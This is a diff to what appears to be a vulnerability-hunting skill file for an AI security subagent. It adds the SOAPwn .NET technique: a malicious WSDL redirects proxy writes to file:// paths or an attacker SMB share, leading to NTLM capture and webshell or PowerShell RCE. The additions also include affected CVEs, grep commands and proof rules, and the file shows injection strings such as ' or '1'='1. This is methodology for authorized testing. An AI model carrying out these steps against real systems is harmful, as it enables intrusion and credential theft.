@@ -1,5 +1,5 @@
 ---
-description: Hunting skill for SOAP/XML web service vulnerabilities. WSDL discovery, XXE, XML bomb, WS-Security bypass, SOAP action spoofing, XML injection, XPath injection.
+description: Hunting skill for SOAP/XML web service vulnerabilities. WSDL discovery, XXE, XML bomb, WS-Security bypass, SOAP action spoofing, XML injection, XPath injection, .NET HTTP client proxy file:// hijack + WSDL-import RCE (SOAPwn, CVE-2025-34392/CVE-2025-13659).
 mode: subagent
 permission:
   read: allow
@@ -143,6 +143,7 @@ SOAP/XML web services are a persistent, high-yield attack surface. The transport
 - **XML bomb / billion-laughs DoS** — nested/recursive entities expand exponentially or quadratically consuming CPU/memory until parse failure (Medium, CWE-776)
 - **WS-Security bypass** — replay of one captured signed envelope, or signature wrapping, executes arbitrary operations as the victim principal (High)
 - **Legacy stack RCE** — WebLogic `wls-wsat` XMLDecoder in the `WorkContext` SOAP header (CVE-2017-10271), .NET SOAP-moniker WSDL parsing CRLF → C# injection (CVE-2017-8759) (Critical)
+- **.NET HTTP client proxy hijack (SOAPwn)** — attacker controls the proxy `Url` (directly or via a malicious WSDL fed to `ServiceDescriptionImporter`) → `file://` writes the SOAP body to disk → NTLM relay (UNC) / arbitrary file overwrite / webshell+PowerShell RCE (CVE-2025-34392 preauth, CVE-2025-13659) (Critical)
 - **WSDL exposure / discovery** — leaked service definitions reveal every operation, parameter type, binding, and often internal endpoint URLs (Low-Medium but arms everything above)
 
 **Asset types that pay most:**
@@ -162,6 +163,8 @@ Response headers: Content-Type: text/xml; application/soap+xml
                   SOAPAction: "..."
                   X-Powered-By: Axis2 / .NET / WebLogic
 APIs accepting XML/soap POST bodies with WSDL discovery: ?WSDL, ?WSDL&, ?wsdl, ?singleWsdl
+SOAPwn .NET surface: ServiceDescriptionImporter, SoapHttpClientProtocol, DiscoveryClientProtocol,
+                    HttpPostClientProtocol, HttpGetClientProtocol, urlwsdl/wsdl URL-fetch params
 ```
 
 **Response header / body signals:**
@@ -173,7 +176,7 @@ APIs accepting XML/soap POST bodies with WSDL discovery: ?WSDL, ?WSDL&, ?wsdl, ?
 **Tech stack signals:**
 - Java: Axis, Axis2, CXF, JAX-WS `wsdlimport`, Saxon, Xalan — XXE + `java:*`/extension RCE surfaces
 - PHP: PHP `SoapClient` / `soap_xmlParseFile` — WSDL-fetch XXE (CVE-2013-1824), type confusion (CVE-2017-8895 class)
-- .NET: ASMX/.svc, SOAP-moniker, `msxsl:script`, WCF/CoreWCF — WS-Security + replay family
+- .NET: ASMX/.svc, SOAP-moniker, `msxsl:script`, WCF/CoreWCF — WS-Security + replay family; `SoapHttpClientProtocol`/`ServiceDescriptionImporter` proxies — SOAPwn `file://` hijack + WSDL-import RCE
 - Devices: D-Link HNAP SOAP interface — SOAPAction header → `system()` command injection
 
 ---
@@ -213,6 +216,8 @@ APIs accepting XML/soap POST bodies with WSDL discovery: ?WSDL, ?WSDL&, ?wsdl, ?
 9. **Test XPath injection** — submit `'` → behavioral/error delta; then boolean `' or '1'='1`; then blind data extraction via `string()`/`substring()`. For XML-backend auth, `1=1` predicate bypass directly demonstrates auth bypass.
 
 10. **Probe legacy-stack weapons** — WebLogic `/wls-wsat/*` with `<work:WorkContext>` XMLDecoder envelope (CVE-2017-10271); D-Link HNAP with command injection inside the `SOAPAction` header.
+
+11. **Test .NET HTTP client proxy hijack / WSDL import (SOAPwn)** — hunt for surfaces where a caller influences a proxy `Url` (or supplies a WSDL to `ServiceDescriptionImporter`). Serve a WSDL whose `soap12:address location="file:///..."` (or UNC `file://attacker/share`) becomes `base.Url`, trigger proxy generation + method invocation, and look for the `Client found response content type of 'application/octet-stream', but expected 'text/xml'` error (write already happened). Escalate: UNC → NTLM capture; webroot path → ASPX/CSHTML webshell (`XmlSerializer` complex args for `runat="server"`); no-arg methods → namespace-carried payload. Full flow in the SOAPwn section below.
 
 **Oracles to record:** (a) entity text reflected in response (in-band XXE); (b) OOB DNS/HTTP callback from external DTD (blind XXE); (c) IAM credential JSON retrieved from metadata endpoint (SSRF→cloud); (d) privileged-op content under allowed-op body shape (SOAPAction spoof); (e) replayed signed envelope executing an unauthorized op; (f) WSDL enumerating internal/admin methods.
 
@@ -271,6 +276,42 @@ SOAP 1.2: Content-Type: application/soap+xml; action="PrivilegedOp"
 
 ---
 
+## .NET HTTP Client Proxy Hijack & WSDL-Import RCE (SOAPwn — watchTowr Labs, BH Europe)
+
+**Root cause (framework-level; Microsoft ruled DONOTFIX twice — docs only).** `HttpWebClientProtocol.GetWebRequest(Uri)` calls `WebRequest.Create(uri)`, which selects the handler by scheme — `http/https` → `HttpWebRequest`, `ftp` → `FtpWebRequest`, `file` → `FileWebRequest` — then casts with `webRequest as HttpWebRequest` (null for non-HTTP, so all HTTP settings are skipped) and **returns the original, uncast request object**. The HTTP settings applied to the discarded cast instance are irrelevant. All five proxy classes inherit this: `SoapHttpClientProtocol`, `DiscoveryClientProtocol`, `HttpSimpleClientProtocol`, `HttpPostClientProtocol`, `HttpGetClientProtocol`. If the attacker controls the proxy's `Url` member, the "HTTP transport" proxy silently becomes a filesystem (or FTP) writer. The class names say HTTP; the docs say HTTP transport; the code says otherwise.
+
+**Impact ladder:**
+1. **NTLM relay / challenge capture (lowest)** — `Url = file://attacker.server/share/poc` (UNC): the SOAP **POST body is written to the attacker's SMB share** while the app's account authenticates → capture/relay the NTLM challenge.
+2. **Arbitrary file write** — `Url = file:///C:/inetpub/wwwroot/poc.aspx`: attacker controls the full path, filename, and extension; the proxy **overwrites existing files**. Content is always a SOAP XML document: `<`/`>` inside simple string args are HTML-encoded (blocks naive ASP/BAT drops), and the payload only works if the attacker also influences SOAP method arguments (int-only args are useless).
+3. **RCE via WSDL import (the powerful path)** — when an app builds a proxy from attacker-supplied WSDL with `System.Web.Services.Description.ServiceDescriptionImporter` (Microsoft's supported codegen workflow), the attacker controls:
+   - **the proxy `Url`** — `<soap12:address location="file:///inetpub/wwwroot/poc.aspx"/>` lands verbatim as `base.Url = "..."` — **no scheme validation**, across all proxy types;
+   - class name, method names, argument names/types (→ SOAP body XML tag names);
+   - then the app compiles the generated C# into a DLL and invokes the attacker-chosen method with attacker-supplied arguments.
+
+**Payload carriers:**
+- **ASPX webshell** — requires complex-typed args deserialized via `XmlSerializer` (default ctor + setters) so XML **attributes** (`runat="server"`) can be smuggled into the SOAP body; `ServiceDescriptionImporter` offers no direct attribute mechanism. Simple string/int-only invocations cannot deliver this.
+- **Namespace smuggling** — the WSDL namespace appears in **every** SOAP body regardless of arguments, so no-arg methods still work: point the namespace URL's query string at CSHTML webshells or PowerShell payloads (incl. `$(command)`). Only `"` is unavailable — construct strings from `char[]`. This alone popped Ivanti EPM and Microsoft PowerShell.
+
+**Signature:** the invoke throws `Client found response content type of 'application/octet-stream', but expected 'text/xml'. The request failed with an empty response` — the filesystem cannot answer SOAP. **The write already completed.**
+
+**Testing flow:**
+1. Find WSDL-consuming surfaces: params/fields named `urlwsdl`/`wsdl`/`wsdlUrl`; "Webservice" data-source configs (Umbraco Forms pattern); SOAP API methods that fetch `XmlTextReader(url + "?wsdl")` → `ServiceDescriptionImporter` → compile → `InvokeWebMethod`. Or direct `Url` assignment influence on any proxy subclass.
+2. Host a malicious WSDL in-scope (or via the OOB listener) with `soap12:address location="file:///..."`.
+3. Trigger generation + invocation; watch for the octet-stream error; retrieve the dropped file if webroot-reachable, or watch your SMB share for the auth.
+4. Choose the carrier: namespace-CSHTML/PS when args are uncontrollable; `XmlSerializer` complex-type ASPX `runat="server"` when they are.
+
+**Confirmed affected (anecdotal — "most definitely more"):** Barracuda Service Center RMM (**CVE-2025-34392** — preauth RCE, one SOAP request to `POST /SCMessaging/scnoc.asmx` `InvokeRemoteMethod{urlwsdl,wsmethod,invalues}`, fixed hotfix 2025.1.1), Ivanti Endpoint Manager (**CVE-2025-13659**), Umbraco 8 CMS (authenticated Forms editor → `BuildAssemblyFromWSDL`), Microsoft PowerShell, SQL Server Integration Services. Microsoft response both times: application issue / user should not consume untrusted input — no framework fix.
+
+**Source-code grep:**
+```bash
+grep -rn "ServiceDescriptionImporter\|SoapHttpClientProtocol\|DiscoveryClientProtocol\|HttpSimpleClientProtocol\|HttpPostClientProtocol\|HttpGetClientProtocol" --include="*.cs"
+grep -rn "WebRequest.Create" --include="*.cs"          # missing (HttpWebRequest) cast = this bug
+grep -rnE "XmlTextReader\(.*\?wsdl" --include="*.cs"  # WSDL fetched from caller URL
+# Black-box: params named urlwsdl/wsdl + ?wsdl fetch endpoints + "Webservice" datasource configs
+```
+
+---
+
 ## Common Root Causes
 
 1. **DTD/external-entity processing left enabled in the SOAP/WSDL parser** — legacy Java/.NET/PHP defaults honor DOCTYPE: Apache SOAP (CVE-2022-40705), PHP WSDL parse (CVE-2013-1824), CXF WSDL/XSD imports (CVE-2026-65432), JAX-WS wsdlimport (CVE-2017-10243).
@@ -281,6 +322,7 @@ SOAP 1.2: Content-Type: application/soap+xml; action="PrivilegedOp"
 6. **WSDL left public in production** — auto-generated service description enumerates operations, types, internal URLs; often includes private/admin methods and internal endpoint hosts.
 7. **Deserialization sinks in SOAP headers** — WebLogic `WorkContext` XMLDecoder (CVE-2017-10271) executed attacker object trees from a SOAP header.
 8. **Low-overhead semantics in device auth** — HNAP login crafted elements / zero-length strncmp comparisons (CVE-2020-8863, CVE-2020-8864) bypass auth on SOAP interfaces.
+9. **HTTP client proxy returns the wrong `WebRequest` type** — `HttpWebClientProtocol.GetWebRequest` casts with `as` and returns the original scheme-selected request, so `file://`/`ftp://` proxy URLs write SOAP bodies to disk / FTP; `ServiceDescriptionImporter` never validates the `soap:address` scheme. Framework-level, Microsoft-documented as application responsibility (SOAPwn).
 
 ---
 
@@ -309,6 +351,7 @@ Minimum reproducible proof before a finding in this class may be classified EXPL
 4. **XML bomb / DoS** — sustained measurable resource exhaustion (CPU/response latency/memory) reproducible across ≥3 attempts from a small payload within authorized constraints, evidence capped safely. Non-reproducible hangs are inconclusive.
 5. **XPath / XML injection / auth bypass** — a denied operation succeeds without privileges (login accepted with injected predicate, or unauthorized XML data returned) or data not otherwise reachable is extracted, demonstrated with before/after request pairs.
 6. **Info-disclosure-only** (WSDL exposure, enumeration) stays POTENTIAL/Informational unless the disclosed WSDL reveals a directly exploitable admin/state-changing method whose exploitation is then proven per the rules above.
+7. **.NET proxy hijack / SOAPwn** — three proof tiers, each requiring the full request/response: (a) **NTLM** = SMB/NTLMv2 challenge captured on your share from the SOAP-body write; (b) **file write** = the octet-stream error PLUS independent retrieval of the written file (webroot fetch-back or share receipt) — the error alone is not proof of which bytes landed; (c) **RCE** = dropped webshell/PS script executed with command output or OOB proof. Write path with no retrievable/triggerable artifact = POTENTIAL.
 
 Every claim ships request (exact headers, `SOAPAction`, envelope) and response (status, fault, data) pairs so triage can reproduce deterministically.
 
@@ -325,6 +368,8 @@ Every claim ships request (exact headers, `SOAPAction`, envelope) and response (
 **Scenario D — .NET SOAP-moniker CRLF → code injection (CVE-2017-8759).** SQL injection via CRLF in a WSDL address value produced generated C# that `csc` compiled — used in-the-wild to deliver FinFisher (CISA KEV). Lesson: WSDL parsing is a code-execution surface; a CRLF in a WSDL address is RCE in .NET SOAP-moniker.
 
 **Scenario E — SOAPAction spoofing on enterprise SOAP (CVE-2022-38712, CVE-2012-3451).** WebSphere JAX-WS and Apache CXF/JBossWS dispatch on the received `SOAPAction` without validating the message body → an MITM/attacker runs unwanted/unauthorized operations. Lesson: cross-check every WSDL operation pair (allowed body + privileged header).
+
+**Scenario F — WSDL import → `file://` write → preauth RCE (Barracuda Service Center RMM, CVE-2025-34392, watchTowr SOAPwn).** An unauthenticated SOAP method `InvokeRemoteMethod(urlwsdl, wsmethod, invalues, ...)` fetched an attacker WSDL, compiled a `SoapHttpClientProtocol` subclass from it, and invoked the chosen method. The WSDL's `<soap12:address location="file:///.../SCMessaging/poc.aspx"/>` set `base.Url` to a filesystem path; the SOAP body containing a `<script runat="server">` webshell (smuggled through `XmlSerializer`-deserialized complex `invalues`) was written to the webroot → preauth RCE in a single POST. Lesson: any `ServiceDescriptionImporter` fed by user input is this chain; the octet-stream-vs-text/xml error means the write succeeded. Also popped Ivanti EPM (CVE-2025-13659), Umbraco 8, PowerShell (namespace-carrier, no args needed).
 
 ---
 
@@ -344,6 +389,7 @@ Distilled from 9 verified public HackerOne SOAP/XML-service disclosures and 25 v
 **CVEs (verified):**
 - XXE: CVE-2022-40705 (Apache SOAP RPCRouterServlet file read), CVE-2013-1824 (PHP SOAP WSDL XXE), CVE-2026-65432 (CXF WSDL/XSD import XXE), CVE-2026-44618 (CXF WS-Transfer XXE), CVE-2021-43090 (predict8 soa-model WSDL XXE), CVE-2017-10243 (JAX-WS wsdlimport insecure parse).
 - RCE: CVE-2017-10271 (WebLogic wls-wsat XMLDecoder), CVE-2017-8759 (.NET SOAP-moniker CRLF→code injection), CVE-2018-16803 (CimScan SOAP SQL execution).
+- SOAPwn / .NET proxy: CVE-2025-34392 (Barracuda Service Center RMM preauth RCE via WSDL→file:// write), CVE-2025-13659 (Ivanti Endpoint Manager); also Umbraco 8, Microsoft PowerShell, SQL Server SSIS (vendor unreleased/DONOTFIX by Microsoft — docs-only).
 - Device/HNAP: CVE-2015-2051 (DIR-645 SOAPAction command injection), CVE-2019-10891 (DIR-806 SOAP header→system()), CVE-2020-8863 (PrivateLogin crafted XML auth bypass), CVE-2020-8864 (zero-length strncmp auth bypass), CVE-2023-34282 (DIR-2150 HNAP crafted auth).
 - SOAPAction spoofing: CVE-2022-38712 (WebSphere JAX-WS), CVE-2012-3451 (CXF/JBossWS).
 - WS-Security: CVE-2026-54783 (CoreWCF signature-covering gap → replay), CVE-2026-41000 (Spring-WS WSS4J ReplayCache not wired).
